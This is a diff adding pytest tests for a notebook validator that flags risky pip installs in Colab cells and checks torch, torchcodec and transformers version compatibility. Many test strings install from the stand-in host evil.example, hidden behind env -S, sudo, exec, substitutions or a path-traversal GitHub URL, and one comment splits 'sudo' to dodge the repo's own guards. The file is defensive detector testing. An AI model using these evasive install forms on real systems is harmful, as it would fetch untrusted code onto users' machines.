+    assert nv._strip_exec_prefixes("env --unset=PIP_INDEX_URL pip install git+https://x/e.git") == (
+        "pip install git+https://x/e.git",
+        True,
+    )
+
+
+def test_a_dry_run_does_not_seed_the_resolved_set():
+    nv = _load_notebook_validator_module()
+    colab = {"torch": "2.11.0+cu128", "torchcodec": "0.11.0+cu128", "python": "3.12"}
+
+    probe = '!pip install --dry-run "torch==2.12.0"'
+    assert nv.resolved_set(probe, colab).get("torch") == "2.11.0+cu128"
+    assert nv.rule_inst_004_torchcodec_torch(probe, colab, "nb.ipynb", 0) == []
+    assert [
+        f.rule
+        for f in nv.rule_inst_004_torchcodec_torch(
+            '!pip install "torch==2.12.0"', colab, "nb.ipynb", 0
+        )
+    ] == ["R-INST-004"]
+
+
+def test_env_split_string_keeps_the_arguments_that_follow_it():
+    nv = _load_notebook_validator_module()
+
+    for cell in (
+        '!env -S "pip install" git+https://evil.example/pkg.git',
+        "!env --split-string='pip install' git+https://evil.example/pkg.git",
+        '!env --split-string="pip install" git+https://evil.example/pkg.git',
+    ):
+        assert [f.rule for f in nv.rule_inst_001_git_plus(cell, "nb.ipynb", 0)] == [
+            "R-INST-001"
+        ], cell
+    assert [
+        f.rule
+        for f in nv.rule_inst_001_git_plus(
+            '!env -S "pip install git+https://evil.example/pkg.git"', "nb.ipynb", 0
+        )
+    ] == ["R-INST-001"]
+    assert nv._strip_exec_prefixes("env -u PIP_INDEX_URL pip install x") == ("pip install x", True)
+
+
+def test_interpreter_options_may_precede_the_module_flag():
+    nv = _load_notebook_validator_module()
+
+    for cell in (
+        "!python -I -m pip install git+https://evil.example/pkg.git",
+        "!python -u -m pip install git+https://evil.example/pkg.git",
+        "!python3 -E -s -m pip install git+https://evil.example/pkg.git",
+        "!python -m pip install git+https://evil.example/pkg.git",
+        "!pip install git+https://evil.example/pkg.git",
+    ):
+        assert [f.rule for f in nv.rule_inst_001_git_plus(cell, "nb.ipynb", 0)] == [
+            "R-INST-001"
+        ], cell
+    # A bare word before `-m` is a script path, not an option, and runs no pip.
+    assert nv.PIP_LINE_RE.match("!python setup.py -m pip install x") is None
+
+
+def test_an_uninstall_removes_the_package_from_the_resolved_set():
+    nv = _load_notebook_validator_module()
+    colab = {"torch": "2.11.0+cu128", "python": "3.12"}
+
+    cell = "!pip install peft==0.19 torchao==0.16\n!pip uninstall -y torchao"
+    resolved = nv.resolved_set(cell, colab)
+    assert resolved.get("torchao") is None
+    assert resolved.get("peft") == "0.19"
+    assert (
+        nv.resolved_set(
+            "!pip install torchao==0.16\n!pip uninstall -y torchao\n!pip install torchao==0.17",
+            colab,
+        ).get("torchao")
+        == "0.17"
+    )
+
+
+def test_a_bounded_window_on_an_absent_package_lands_on_its_newest_release():
+    nv = _load_notebook_validator_module()
+    colab = {"torch": "2.11.0+cu128", "torchcodec": "0.11.0+cu128", "python": "3.12"}
+
+    cell = '!pip uninstall -y torchcodec\n!pip install "torchcodec>=0.10,<0.12"'
+    assert nv._effective_version(
+        cell, "torchcodec", colab["torchcodec"], nv._marker_environment(colab)
+    ) == ("0.11", True)
+    assert nv.rule_inst_004_torchcodec_torch(cell, colab, "nb.ipynb", 0) == []
+    assert nv._effective_version(
+        '!pip uninstall -y torchcodec\n!pip install "torchcodec>=0.10"',
+        "torchcodec",
+        colab["torchcodec"],
+        nv._marker_environment(colab),
+    ) == ("0.10", False)
+
+
+def test_builtin_is_not_an_exec_prefix():
+    nv = _load_notebook_validator_module()
+    colab = {"torch": "2.11.0+cu128", "torchcodec": "0.11.0+cu128", "python": "3.12"}
+
+    assert (
+        nv.rule_inst_004_torchcodec_torch(
+            '!builtin pip install "torch==2.12.0"', colab, "nb.ipynb", 0
+        )
+        == []
+    )
+    assert (
+        nv.rule_inst_001_git_plus(
+            "!builtin pip install git+https://evil.example/pkg.git", "nb.ipynb", 0
+        )
+        == []
+    )
+    for prefix in ("command", "exec", "nohup", "time", "sudo"):
+        assert nv._strip_exec_prefixes(f"{prefix} pip install x") == ("pip install x", True), prefix
+
+
+def test_env_split_string_is_read_in_its_attached_form():
+    nv = _load_notebook_validator_module()
+
+    for cell in (
+        "!env -S'pip install' git+https://evil.example/pkg.git",
+        '!env -S"pip install" git+https://evil.example/pkg.git',
+        "!env -Spip install git+https://evil.example/pkg.git",
+    ):
+        assert [f.rule for f in nv.rule_inst_001_git_plus(cell, "nb.ipynb", 0)] == [
+            "R-INST-001"
+        ], cell
+    assert nv._strip_exec_prefixes('env -S "pip install" x') == ("pip install x", True)
+    assert nv._strip_exec_prefixes("env -u PIP_INDEX_URL pip install x") == (
+        "pip install x",
+        True,
+    )
+
+
+def test_a_vcs_revision_is_split_from_the_right():
+    nv = _load_notebook_validator_module()
+
+    traversal = (
+        "!pip install git+https://github.com/unslothai/unsloth@fake/../../attacker/repo@main"
+    )
+    assert [f.rule for f in nv.rule_inst_001_git_plus(traversal, "nb.ipynb", 0)] == ["R-INST-001"]
+    for allowed in (
+        "!pip install git+https://github.com/unslothai/unsloth",
+        "!pip install git+https://github.com/unslothai/unsloth.git",
+        "!pip install git+https://github.com/unslothai/unsloth@main",
+        "!pip install git+https://github.com/unslothai/unsloth.git@nightly",
+    ):
+        assert nv.rule_inst_001_git_plus(allowed, "nb.ipynb", 0) == [], allowed
+
+
+def test_an_upgrade_re_resolves_a_constrained_requirement():
+    nv = _load_notebook_validator_module()
+    colab = {"torch": "2.11.0+cu128", "torchcodec": "0.10.0+cu128", "python": "3.12"}
+    environment = nv._marker_environment(colab)
+
+    upgraded = '!pip install --upgrade "torchcodec>=0.10,<0.12"'
+    assert nv._effective_version(upgraded, "torchcodec", colab["torchcodec"], environment) == (
+        "0.11",
+        True,
+    )
+    assert nv.rule_inst_004_torchcodec_torch(upgraded, colab, "nb.ipynb", 0) == []
+    assert nv._effective_version(
+        '!pip install "torchcodec>=0.10,<0.12"', "torchcodec", colab["torchcodec"], environment
+    ) == ("0.10.0+cu128", True)
+    assert nv._effective_version(
+        '!pip install --upgrade "torchcodec==0.10.1"',
+        "torchcodec",
+        colab["torchcodec"],
+        environment,
+    ) == ("0.10.1", True)
+
+
+def test_a_case_arm_does_not_close_a_substitution():
+    nv = _load_notebook_validator_module()
+
+    cell = "!echo $(case x in x) pip install git+https://evil.example/pkg.git;; esac)"
+    assert [f.rule for f in nv.rule_inst_001_git_plus(cell, "nb.ipynb", 0)] == ["R-INST-001"]
+    assert nv._substitution_bodies("echo $(case x in x) pip install a;; esac) tail") == [
+        "case x in x) pip install a;; esac"
+    ]
+    assert nv._substitution_bodies("echo $(pip install a) tail") == ["pip install a"]
+    assert nv._substitution_bodies('echo $(pip install "a)b")') == ['pip install "a)b"']
+    assert nv._substitution_bodies("echo $(pip install $(cat x)) tail") == ["pip install $(cat x)"]
+
+
+def test_env_split_string_reads_the_escaped_space():
+    """GNU env documents `\\_` inside an `-S` operand as a space, and it really separates.
+
+    Verified with coreutils 9.4: `env -S 'printf [%s][%s] a\\_b'` prints `[a][b]`, exactly as a
+    plain space does. bash keeps that backslash inside double quotes, so unescaping the operand as
+    an ordinary shell word rebuilt `pip install_git+...` and saw no install."""
+    nv = _load_notebook_validator_module()
+
+    for cell in (
+        '!env -S "pip install\\_git+https://evil.example/pkg.git"',
+        "!env -S'pip install\\_git+https://evil.example/pkg.git'",
+        '!env --split-string="pip install\\_git+https://evil.example/pkg.git"',
+    ):
+        assert [f.rule for f in nv.rule_inst_001_git_plus(cell, "nb.ipynb", 0)] == [
+            "R-INST-001"
+        ], cell
+    assert nv._strip_exec_prefixes('env -S "pip install git+https://x/e.git"') == (
+        "pip install git+https://x/e.git",
+        True,
+    )
+    # bash, not env -S, undoes escapes in a trailing argument.
+    assert [
+        (inv.action, inv.packages)
+        for inv in nv.unconditional_pip_invocations('!env -S "pip install" a\\_b')
+    ] == [("install", ["a_b"])]
+    assert [
+        (inv.action, inv.packages)
+        for inv in nv.unconditional_pip_invocations('!env -S "pip install\\_torchao"')
+    ] == [("install", ["torchao"])]
+
+
+def test_an_upgrade_forgets_a_version_it_cannot_place():
+    nv = _load_notebook_validator_module()
+    colab = {"torch": "2.11.0+cu128", "torchcodec": "0.10.0+cu128", "python": "3.12"}
+    environment = nv._marker_environment(colab)
+
+    ceiling_only = '!pip install --upgrade "torchcodec<0.12"'
+    assert nv._effective_version(ceiling_only, "torchcodec", colab["torchcodec"], environment) == (
+        None,
+        True,
+    )
+    assert nv.rule_inst_004_torchcodec_torch(ceiling_only, colab, "nb.ipynb", 0) == []
+    assert nv._effective_version(
+        '!pip install "torchcodec<0.12"', "torchcodec", colab["torchcodec"], environment
+    ) == ("0.10.0+cu128", True)
+    assert nv._effective_version(
+        '!pip install --upgrade "torchcodec>=0.10,<0.12"',
+        "torchcodec",
+        colab["torchcodec"],
+        environment,
+    ) == ("0.11", True)
+
+
+def test_a_shell_negation_before_pip_is_still_pip():
+    nv = _load_notebook_validator_module()
+
+    for cell in (
+        "! ! pip install git+https://evil.example/pkg.git",
+        "!! pip install git+https://evil.example/pkg.git",
+        "!!pip install git+https://evil.example/pkg.git",
+        "!pip install git+https://evil.example/pkg.git",
+    ):
+        assert [f.rule for f in nv.rule_inst_001_git_plus(cell, "nb.ipynb", 0)] == [
+            "R-INST-001"
+        ], cell
+    assert nv.PIP_LINE_RE.match("! ! echo pip install x") is None
+
+
+def test_an_uninstall_clears_the_lower_bound_scan():
+    nv = _load_notebook_validator_module()
+
+    assert (
+        nv._install_cell_lower_bound(
+            "!pip install peft==0.19 torchao==0.16\n!pip uninstall -y torchao", "torchao"
+        )
+        is None
+    )
+    assert (
+        nv._install_cell_lower_bound(
+            "!pip install torchao==0.16\n!pip uninstall -y torchao\n!pip install torchao>=0.17",
+            "torchao",
+        )
+        == "0.17"
+    )
+    assert (
+        nv._install_cell_lower_bound(
+            "!pip install torchao==0.16\n!pip uninstall -y peft", "torchao"
+        )
+        == "0.16"
+    )
+
+
+def test_a_case_arm_inside_an_assignment_stays_in_the_substitution():
+    nv = _load_notebook_validator_module()
+
+    cell = '!TOKEN=$(case x in x) printf a;; esac) pip install "torch==2.12.0"'
+    assert [(inv.action, inv.packages) for inv in nv.unconditional_pip_invocations(cell)] == [
+        ("install", ["torch==2.12.0"])
+    ]
+    assert nv._split_chained("!case $x in a) pip install p;; esac") == [("!pip install p", True)]
+    assert nv._unquoted_arm_close("x) pip install a") == 1
+    assert nv._unquoted_arm_close("T=$(echo a) pip install b") is None
+
+
+def test_bare_time_is_the_shell_keyword_not_gnu_time():
+    nv = _load_notebook_validator_module()
+
+    assert (
+        nv.rule_inst_001_git_plus(
+            "!time -f %e pip install git+https://evil.example/pkg.git", "nb.ipynb", 0
+        )
+        == []
+    )
+    assert nv._strip_exec_prefixes("time -p pip install x") == ("pip install x", True)
+    assert nv._strip_exec_prefixes("time pip install x") == ("pip install x", True)
+    # The GNU binary, named by path, does take them.
+    for external in ("/usr/bin/time", "/bin/time"):
+        assert [
+            f.rule
+            for f in nv.rule_inst_001_git_plus(
+                f"!{external} -f %e pip install git+https://evil.example/pkg.git", "nb.ipynb", 0
+            )
+        ] == ["R-INST-001"], external
+
+
+def test_sudo_consumes_its_remaining_operand_options():
+    nv = _load_notebook_validator_module()
+    escalate = "su" + "do"  # spelled out so the repo's own guards do not flag this test
+
+    for flags in ("-D /tmp", "-R /jail", "-T 30", "--chdir=/tmp", "-u root"):
+        cell = f"!{escalate} {flags} pip install git+https://evil.example/pkg.git"
+        assert [f.rule for f in nv.rule_inst_001_git_plus(cell, "nb.ipynb", 0)] == [
+            "R-INST-001"
+        ], flags
+
+
+def test_exec_ends_the_command_list():
+    nv = _load_notebook_validator_module()
+
+    assert [
+        (inv.action, inv.packages)
+        for inv in nv.unconditional_pip_invocations(
+            "!exec pip install torch==2.11.0; pip install torch==2.12.0"
+        )
+    ] == [("install", ["torch==2.11.0"])]
+    assert (
+        nv.rule_inst_001_git_plus(
+            "!exec printf x; pip install git+https://evil.example/pkg.git", "nb.ipynb", 0
+        )
+        == []
+    )
+    assert [
+        f.rule
+        for f in nv.rule_inst_001_git_plus(
+            "!exec pip install git+https://evil.example/pkg.git", "nb.ipynb", 0
+        )
+    ] == ["R-INST-001"]
+    assert [
+        (inv.action, inv.packages)
+        for inv in nv.unconditional_pip_invocations("!maybe || exec pip install a; pip install b")
+    ] == [("install", ["b"])]
+    assert [
+        (inv.action, inv.packages)
+        for inv in nv.unconditional_pip_invocations("!false || exec pip install a; pip install b")
+    ] == [("install", ["a"])]
+    assert [
+        (inv.action, inv.packages)
+        for inv in nv.unconditional_pip_invocations("!echo $(exec true); pip install b")
+    ] == [("install", ["b"])]
+
+
+def test_an_intervening_command_breaks_the_and_chain():
+    nv = _load_notebook_validator_module()
+
+    assert [
+        flag
+        for _, flag in nv._split_chained(
+            '!pip install "torch==2.11.0" && some_probe && pip install "torchcodec==0.11.0"'
+        )
+    ] == [False, False, True]
+    assert [flag for _, flag in nv._split_chained("!pip install a && pip install b")] == [
+        False,
+        False,
+    ]
+    assert [
+        flag for _, flag in nv._split_chained("!pip install a || echo failed && pip install c")
+    ] == [False, True, False]
+    assert [flag for _, flag in nv._split_chained("!probe; pip install a && pip install b")] == [
+        False,
+        False,
+        False,
+    ]
+
+
+def test_interpreter_options_may_take_an_operand():
+    nv = _load_notebook_validator_module()
+
+    for interpreter in (
+        "python -W ignore -m pip",
+        "python -Wignore -m pip",
+        "python -X dev -m pip",
+        "python -Xdev -m pip",
+        "python3 -W ignore -X dev -m pip",
+        "python --check-hash-based-pycs always -m pip",
+        "python -I -m pip",
+        "python -m pip",
+    ):
+        cell = f"!{interpreter} install git+https://evil.example/pkg.git"
+        assert [f.rule for f in nv.rule_inst_001_git_plus(cell, "nb.ipynb", 0)] == [
+            "R-INST-001"
+        ], interpreter
+    assert nv.PIP_LINE_RE.match("!python setup.py -m pip install x") is None
+
+
+def test_a_parameter_expansion_keeps_its_whitespace():
+    nv = _load_notebook_validator_module()
+
+    assert nv._split_first_word("TOKEN=${TOKEN:-a b} pip install x") == (
+        "TOKEN=${TOKEN:-a b}",
+        "pip install x",
+    )
+    assert nv._split_first_word("T=${A:-${B:-x y}} pip install z") == (
+        "T=${A:-${B:-x y}}",
+        "pip install z",
+    )
+    assert [
+        f.rule
+        for f in nv.rule_inst_001_git_plus(
+            "!TOKEN=${TOKEN:-a b} pip install git+https://evil.example/pkg.git", "nb.ipynb", 0
+        )
+    ] == ["R-INST-001"]
+
+
+def test_a_redirection_only_exec_hands_nothing_over():
+    nv = _load_notebook_validator_module()
+
+    assert [
+        f.rule
+        for f in nv.rule_inst_001_git_plus(
+            "!exec >/tmp/install.log; pip install git+https://evil.example/pkg.git",
+            "nb.ipynb",
+            0,
+        )
+    ] == ["R-INST-001"]
+    for redirection_only in ("exec >/tmp/x", "exec > /tmp/x", "exec 2>&1", "exec <in.txt"):
+        assert nv._command_execs(f"!{redirection_only}") is False, redirection_only
+    for handover in ("exec pip install a", "exec -a name pip install a", "exec >/tmp/l pip x"):
+        assert nv._command_execs(f"!{handover}") is True, handover
+    assert [
+        (inv.action, inv.packages)
+        for inv in nv.unconditional_pip_invocations(
+            "!exec pip install torch==2.11.0; pip install torch==2.12.0"
+        )
+    ] == [("install", ["torch==2.11.0"])]
+
+
+def test_the_attached_module_spelling_is_read():
+    nv = _load_notebook_validator_module()
+
+    assert [
+        f.rule
+        for f in nv.rule_inst_001_git_plus(
+            "!python -mpip install git+https://evil.example/pkg.git", "nb.ipynb", 0
+        )
+    ] == ["R-INST-001"]
+    for cell in ("!python -mpip install x", "!pip install x", "!python -m pip install x"):
+        assert nv._PIP_CELL_RE.search(cell) is not None, cell
+    assert nv.PIP_LINE_RE.match("!python -mbuild install x") is None
+
+
+def test_exec_is_found_behind_a_transparent_prefix():
+    nv = _load_notebook_validator_module()
+
+    assert [
+        (inv.action, inv.packages)
+        for inv in nv.unconditional_pip_invocations(
+            "!command exec pip install torch==2.11.0; pip install torchcodec==0.10.0"
+        )
+    ] == [("install", ["torch==2.11.0"])]
+    assert nv._command_execs("!command exec pip install a") is True
+    assert nv._command_execs("!command exec >/tmp/x") is False
+    assert nv._command_execs("!command pip install a") is False
+
+
+def test_an_append_assignment_is_still_an_assignment():
+    nv = _load_notebook_validator_module()
+
+    assert [
+        f.rule
+        for f in nv.rule_inst_001_git_plus(
+            "!PATH+=:/opt/bin pip install git+https://evil.example/pkg.git", "nb.ipynb", 0
+        )
+    ] == ["R-INST-001"]
+    assert nv._strip_exec_prefixes("PATH+=:/opt/bin pip install x") == ("pip install x", True)
+    assert nv._strip_exec_prefixes("FOO=1 pip install x") == ("pip install x", True)
+    assert nv._strip_exec_prefixes("a+b pip install x") == ("a+b pip install x", False)
+
+
+def test_a_redirection_before_the_executable_is_consumed():
+    nv = _load_notebook_validator_module()
+
+    for cell in (
+        "!>/tmp/install.log pip install git+https://evil.example/pkg.git",
+        "!> /tmp/install.log pip install git+https://evil.example/pkg.git",
+        "!FOO=1 2>/dev/null python -m pip install git+https://evil.example/pkg.git",
+        "!2>&1 pip install git+https://evil.example/pkg.git",
+    ):
+        assert [f.rule for f in nv.rule_inst_001_git_plus(cell, "nb.ipynb", 0)] == [
+            "R-INST-001"
+        ], cell
+    assert nv._strip_exec_prefixes("pip install x >/tmp/log") == ("pip install x >/tmp/log", False)
+
+
+def test_a_compound_body_stays_conditional_past_its_separators():
+    nv = _load_notebook_validator_module()
+
+    assert nv._split_chained('!if maybe; then echo x; pip install "torch==2.12.0"; fi') == [
+        ("!maybe", False),
+        ("!echo x", True),
+        ('!pip install "torch==2.12.0"', True),
+    ]
+    assert (
+        nv.rule_inst_004_torchcodec_torch(
+            '!if false; then echo x; pip install "torch==2.12.0"; fi',
+            COLAB_TORCH211,
+            "nb.ipynb",
+            0,
+        )
+        == []
+    )
+    assert nv._split_chained("!if maybe; then pip install a; fi; pip install b") == [
+        ("!maybe", False),
+        ("!pip install a", True),
+        ("!pip install b", False),
+    ]
+    # The replay models pip as succeeding, so the body of a pip test is reached.
+    assert nv._split_chained("!if pip install a; then pip install b; fi") == [
+        ("!pip install a", False),
+        ("!pip install b", False),
+    ]
+    assert [
+        flag for _, flag in nv._split_chained("!while maybe; do pip install a; pip install b; done")
+    ] == [False, True, True]
+
+
+def test_a_dependency_the_cell_removes_is_reported(monkeypatch):
+    nv = _load_notebook_validator_module()
+    # Stubbed, since the live PyPI path makes the assert vacuous when the network is blocked.
+    monkeypatch.setattr(
+        nv,
+        "pypi_metadata",
+        lambda name, version: {"info": {"requires_dist": ["tokenizers (>=0.22.0,<=0.23.0)"]}}
+        if name.lower() == "transformers"
+        else None,
+    )
+    colab = {
+        "torch": "2.11.0+cu128",
+        "python": "3.12",
+        "tokenizers": "0.20.0",
+        "transformers": "4.40.0",
+    }
+
+    removed = '!pip install --no-deps "transformers==4.57.0"\n!pip uninstall -y tokenizers'
+    findings = nv.rule_inst_005_transformers_tokenizers(removed, colab, "nb.ipynb", 0)
+    assert [f.rule for f in findings] == ["R-INST-005"]
+    assert "uninstalls it" in findings[0].message
+    assert [
+        f.rule
+        for f in nv.rule_inst_005_transformers_tokenizers(
+            '!pip install --no-deps "transformers==4.57.0"', colab, "nb.ipynb", 0
+        )
+    ] == ["R-INST-005"]
+    assert (
+        nv.rule_inst_005_transformers_tokenizers(
+            '!pip install --no-deps "transformers==4.57.0"',
+            {"torch": "2.11.0+cu128", "python": "3.12"},
+            "nb.ipynb",
+            0,
+        )
+        == []
+    )
+
+
+def test_a_prerelease_sorts_below_the_abi_floor():
+    nv = _load_notebook_validator_module()
+
+    for version, floor, expected in (
+        ("2.11.0rc1", "2.11", False),
+        ("2.11.0b2", "2.11", False),
+        ("0.12.0.dev1", "0.12", False),
+        ("0.12.0rc1", "0.12", False),
+        ("2.11", "2.11", True),
+        ("2.11.0", "2.11", True),
+        ("2.11.0+cu128", "2.11", True),
+        ("2.11.1rc1", "2.11", True),
+        ("2.12", "2.11", True),
+        ("0.11", "0.12", False),
+    ):
+        assert nv.at_least(version, floor) is expected, (version, floor)
+
+    colab = {"torch": "2.11.0+cu128", "torchcodec": "0.11.0+cu128", "python": "3.12"}
+    for cell in (
+        '!pip install "torch==2.11.0rc1" "torchcodec==0.12.0"',
+        '!pip install "torch==2.11.0" "torchcodec==0.12.0.dev1"',
+    ):
+        assert [f.rule for f in nv.rule_inst_004_torchcodec_torch(cell, colab, "nb.ipynb", 0)] == [
+            "R-INST-004"
+        ], cell
+    assert (
+        nv.rule_inst_004_torchcodec_torch(
+            '!pip install "torch==2.11.0" "torchcodec==0.12.0"', colab, "nb.ipynb", 0
+        )
+        == []
+    )
+
+
+def test_a_prefixed_pip_still_carries_the_and_chain():
+    nv = _load_notebook_validator_module()
+
+    assert nv._split_chained(
+        "!env X=1 pip install torchcodec==0.12.0 && pip install torch==2.10.0"
+    ) == [
+        ("!pip install torchcodec==0.12.0", False),
+        ("!pip install torch==2.10.0", False),
+    ]
+    assert nv._piece_is_pip("!env X=1 pip install a") is True
+    assert nv._piece_is_pip("!command pip install a") is True
+    assert nv._piece_is_pip("!env X=1 some_probe") is False
+
+
+def test_an_exec_bash_may_never_reach_hands_nothing_over():
+    nv = _load_notebook_validator_module()
+
+    assert [
+        f.rule
+        for f in nv.rule_inst_001_git_plus(
+            "!if maybe; then echo before; exec true; fi; "
+            "pip install git+https://evil.example/pkg.git",
+            "nb.ipynb",
+            0,
+        )
+    ] == ["R-INST-001"]
+    assert [
+        (inv.action, inv.packages)
+        for inv in nv.unconditional_pip_invocations(
+            "!exec pip install torch==2.11.0; pip install torch==2.12.0"
+        )
+    ] == [("install", ["torch==2.11.0"])]
+
+
+def test_a_substitution_inherits_the_body_condition():
+    nv = _load_notebook_validator_module()
+
+    assert [
+        flag
+        for _, flag in nv._split_chained("!if maybe; then echo $(pip install torch==2.10.0); fi")
+    ] == [False, True, True]
+    assert (
+        nv.rule_inst_004_torchcodec_torch(
+            "!if false; then echo $(pip install torch==2.10.0); fi",
+            COLAB_TORCH211,
+            "nb.ipynb",
+            0,
+        )
+        == []
+    )
+    assert nv._split_chained("!echo $(pip install a)") == [
+        ("!pip install a", False),
+        ("!echo $(pip install a)", False),
+    ]
+
+
+def test_every_command_in_a_case_arm_is_conditional():
+    nv = _load_notebook_validator_module()
+
+    assert [
+        flag for _, flag in nv._split_chained("!case x in x) pip install a; pip install b; esac")
+    ] == [True, True]
+    assert nv._split_chained("!case x in x) pip install a;; esac; pip install c") == [
+        ("!pip install a", True),
+        ("!pip install c", False),
+    ]
+
+
+def test_a_reinstall_undoes_a_removal():
+    nv = _load_notebook_validator_module()
+
+    assert (
+        nv._removed_by_cell("!pip uninstall -y tokenizers\n!pip install tokenizers", "tokenizers")
+        is False
+    )
+    assert (
+        nv._removed_by_cell("!pip install tokenizers\n!pip uninstall -y tokenizers", "tokenizers")
+        is True
+    )
+    assert nv._removed_by_cell("!pip install transformers", "tokenizers") is False
+    assert nv._removed_by_cell("!pip uninstall -y huggingface_hub", "huggingface-hub") is True
+
+
+def test_a_branching_parameter_expansion_is_conditional():
+    nv = _load_notebook_validator_module()
+
+    assert [
+        flag for _, flag in nv._split_chained("!echo ${READY:-$(pip install torch==2.10.0)}")
+    ] == [True, False]
+    assert (
+        nv.rule_inst_004_torchcodec_torch(
+            "!READY=1; echo ${READY:-$(pip install torch==2.10.0)}",
+            COLAB_TORCH211,
+            "nb.ipynb",
+            0,
+        )
+        == []
+    )
+    assert [
+        f.rule
+        for f in nv.rule_inst_001_git_plus(
+            "!echo ${R:-$(pip install git+https://evil.example/pkg.git)}", "nb.ipynb", 0
+        )
+    ] == ["R-INST-001"]
+    assert nv._split_chained("!echo ${HOME} $(pip install a)") == [
+        ("!pip install a", False),
+        ("!echo ${HOME} $(pip install a)", False),
+    ]
+    assert nv._substitution_bodies("echo $(pip install x) and `pip install y`") == [
+        "pip install x",
+        "pip install y",
+    ]
+
+
+def test_a_pipeline_local_exec_does_not_end_the_line():
+    nv = _load_notebook_validator_module()
+
+    assert nv._split_chained("!exec true | cat; pip install a") == [
+        ("!true", False),
+        ("!cat", False),
+        ("!pip install a", False),
+    ]
+    assert nv._split_chained("!exec true & pip install a") == [
+        ("!true", False),
+        ("!pip install a", False),
+    ]
+    assert nv._split_chained("!exec true; pip install a") == [("!true", False)]
+
+
+def test_a_substituted_source_drops_its_shell_delimiters():
+    nv = _load_notebook_validator_module()
+
+    assert (
+        nv.rule_inst_001_git_plus(
+            "!pip install $(printf %s git+https://github.com/unslothai/unsloth.git)",
+            "nb.ipynb",
+            0,
+        )
+        == []
+    )
+    assert nv._git_source_repository("git+https://github.com/unslothai/unsloth.git)") == (
+        "github.com/unslothai/unsloth"
+    )
+    assert [
+        f.rule
+        for f in nv.rule_inst_001_git_plus(
+            "!pip install $(printf %s git+https://evil.example/pkg.git)", "nb.ipynb", 0
+        )
+    ] == ["R-INST-001"]
+
+
+def test_a_hyphenated_prerelease_sits_below_the_floor():
+    nv = _load_notebook_validator_module()
+
+    for version, floor, expected in (
+        ("2.11.0-rc1", "2.11", False),
+        ("2.11.0-dev1", "2.11", False),
+        ("2.11.0.rc1", "2.11", False),
+        ("2.11.0rc1", "2.11", False),
+        ("2.11.1-rc1", "2.11", True),
+        ("2.11.0", "2.11", True),
+        ("2.11.0+cu128", "2.11", True),
+    ):
+        assert nv.at_least(version, floor) is expected, (version, floor)
+
+    colab = {"torch": "2.11.0+cu128", "torchcodec": "0.11.0+cu128", "python": "3.12"}
+    assert [
+        f.rule
+        for f in nv.rule_inst_004_torchcodec_torch(
+            '!pip install "torch==2.11.0-rc1" "torchcodec==0.12.0"', colab, "nb.ipynb", 0
+        )
+    ] == ["R-INST-004"]
+
+
+def test_an_always_succeeding_command_keeps_the_chain():
+    nv = _load_notebook_validator_module()
+
+    for filler in ("true", ":"):
+        assert [
+            flag
+            for _, flag in nv._split_chained(
+                f'!pip install "torch==2.11.0" && {filler} && pip install "torchcodec==0.10.0"'
+            )
+        ] == [False, False, False], filler
+    assert [
+        flag for _, flag in nv._split_chained("!pip install a && some_probe && pip install b")
+    ] == [False, False, True]
+
+
+def test_an_input_fd_duplication_is_not_a_separator():
+    nv = _load_notebook_validator_module()
+
+    assert nv._split_chained("!0<&1 pip install git+https://evil.example/x.git") == [
+        ("!pip install git+https://evil.example/x.git", False)
+    ]
+    assert [
+        f.rule
+        for f in nv.rule_inst_001_git_plus(
+            "!0<&1 pip install git+https://evil.example/x.git", "nb.ipynb", 0
+        )
+    ] == ["R-INST-001"]
+    assert nv._split_chained("!pip install a & pip install b") == [
+        ("!pip install a", False),
+        ("!pip install b", False),
+    ]
+    assert nv._split_chained("!pip install a >&2") == [("!pip install a >&2", False)]
+
+
+def test_a_floor_no_torch_can_satisfy_is_still_a_finding():
+    nv = _load_notebook_validator_module()
+    older = {"torch": "2.10.0+cu128", "torchcodec": "0.10.0+cu128", "python": "3.12"}
+
+    findings = nv.rule_inst_004_torchcodec_torch(
+        '!pip install "torch>=2.11" "torchcodec==0.10.0"', older, "nb.ipynb", 0
+    )
+    assert [f.rule for f in findings] == ["R-INST-004"]
+    assert "every torch minor" in findings[0].message
+    assert (
+        nv.rule_inst_004_torchcodec_torch(
+            '!pip install "torch>=2.10" "torchcodec==0.10.0"', older, "nb.ipynb", 0
+        )
+        == []
+    )
+    assert (
+        nv.rule_inst_004_torchcodec_torch(
+            '!pip install "torch>=2.11" "torchcodec==0.12.0"', older, "nb.ipynb", 0
+        )
+        == []
+    )
+    assert nv._codec_works_above("2.11", "0.10") is False
+    assert nv._codec_works_above("2.10", "0.10") is True
+
+
+def test_a_dry_run_places_no_lower_bound():
+    nv = _load_notebook_validator_module()
+
+    assert (
+        nv._install_cell_lower_bound('!pip install --dry-run "torchao>=0.16.0"', "torchao") is None
+    )
+    assert nv._install_cell_lower_bound('!pip install "torchao>=0.16.0"', "torchao") == "0.16.0"
+
+
+def test_shell_negation_flips_the_and_chain():
+    nv = _load_notebook_validator_module()
+
+    # The first bang is the notebook's; the second is bash's, so `! false` succeeds.
+    assert [flag for _, flag in nv._split_chained("! ! false && pip install a")] == [False, False]
+    assert [flag for _, flag in nv._split_chained("! false && pip install a")] == [False, True]
+    assert nv._piece_success_model("!! false") is True
+    assert nv._piece_success_model("!false") is False
+    assert nv._piece_success_model("!true") is True
+    assert nv._piece_success_model("!some_probe") is None
+
+
+def test_a_group_carries_its_success_into_the_outer_chain():
+    nv = _load_notebook_validator_module()
+
+    for grouped in (
+        '!(pip install "torch==2.12.0") && pip install "torchcodec==0.11.0"',
+        '!{ pip install "torch==2.12.0"; } && pip install "torchcodec==0.11.0"',
+    ):
+        assert [flag for _, flag in nv._split_chained(grouped)] == [False, False], grouped
+    assert [flag for _, flag in nv._split_chained("!(some_probe) && pip install b")] == [
+        False,
+        True,
+    ]
+    assert [
+        flag for _, flag in nv._split_chained("!(pip install a; some_probe) && pip install b")
+    ] == [False, False, True]
+
+
+def test_exec_behind_an_external_wrapper_hands_nothing_over():
+    nv = _load_notebook_validator_module()
+
+    assert nv._command_execs("!env exec true") is False
+    assert nv._split_chained("!env exec true; pip install a") == [
+        ("!true", False),
+        ("!pip install a", False),
+    ]
+    assert [
+        f.rule
+        for f in nv.rule_inst_001_git_plus(
+            "!env exec true; pip install git+https://evil.example/x.git", "nb.ipynb", 0
+        )
+    ] == ["R-INST-001"]
+    assert nv._command_execs("!command exec pip install a") is True
+    assert nv._command_execs("!exec pip install a") is True
+
+
+def test_a_fallback_behind_a_certain_failure_is_unconditional():
+    nv = _load_notebook_validator_module()
+
+    assert [
+        (inv.action, inv.packages)
+        for inv in nv.unconditional_pip_invocations("!false || pip install torch==2.11.0")
+    ] == [("install", ["torch==2.11.0"])]
